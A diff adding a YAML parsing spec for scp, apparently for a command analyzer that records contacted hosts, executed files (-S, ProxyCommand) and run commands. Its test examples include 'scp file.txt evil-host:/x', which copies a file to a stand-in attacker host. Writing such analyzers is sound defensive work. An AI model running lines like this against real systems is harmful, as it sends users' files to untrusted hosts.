@@ -1,0 +1,52 @@
+names: [scp]
+by: flags
+options:
+  "-3": null
+  "-4": null
+  "-6": null
+  "-A": null
+  "-B": null
+  "-C": null
+  "-O": null
+  "-R": null
+  "-T": null
+  "-p": null
+  "-q": null
+  "-r": null
+  "-s": null
+  "-v": null
+  "-J": {kind: host}
+  "-o": {kind: setting, host: {re: "\\A\\s*(?:proxyjump|hostname)(?:\\s*=\\s*|\\s+)[\"']?(?!none\\b)([^\"']+)", ignorecase: true},
+         keys: {proxycommand: line, userknownhostsfile: text,
+         globalknownhostsfile: text, identityfile: text, certificatefile: text, identityagent: text, controlpath: text,
+         controlmaster: text, controlpersist: text, stricthostkeychecking: text, identitiesonly: text,
+         hostkeyalias: text, user: text, port: text, connecttimeout: text, connectionattempts: text,
+         serveraliveinterval: text, serveralivecountmax: text, loglevel: text, batchmode: text,
+         passwordauthentication: text, pubkeyauthentication: text, preferredauthentications: text,
+         kbdinteractiveauthentication: text, gssapiauthentication: text, hostkeyalgorithms: text,
+         pubkeyacceptedkeytypes: text, pubkeyacceptedalgorithms: text, kexalgorithms: text, ciphers: text, macs: text,
+         compression: text, forwardagent: text, forwardx11: text, requesttty: text, addressfamily: text,
+         tcpkeepalive: text, updatehostkeys: text, checkhostip: text, hashknownhosts: text,
+         numberofpasswordprompts: text, exitonforwardfailure: text, visualhostkey: text}}
+  "-F": {kind: file, role: config}
+  "-S": {kind: file, role: executed}
+operands:
+  # a `scp://host/path` is read as any URL is
+  - {kind: host, forms: [remote], repeat: true, matches: {re: "(?!.*://).*", dotall: true}}
+examples:
+  - line: "scp f.txt scp://u@gw01:22/x"
+    contacts: [gw01]
+  - line: "scp -o IdentityFile=evil.io f.txt jumpbox:/x"
+    contacts: [jumpbox]
+    mentions: [evil.io]
+  - line: "scp -S ./myssh f.txt jumpbox:/x"
+    contacts: [jumpbox]
+    files: {exec: [./myssh]}
+  - line: "scp f.txt jumpbox:/x"
+    contacts: [jumpbox]
+    files: {}
+    runs: [scp]
+  - line: "scp file.txt evil-host:/x"
+    contacts: [evil-host]
+    files: {}
+    runs: [scp]
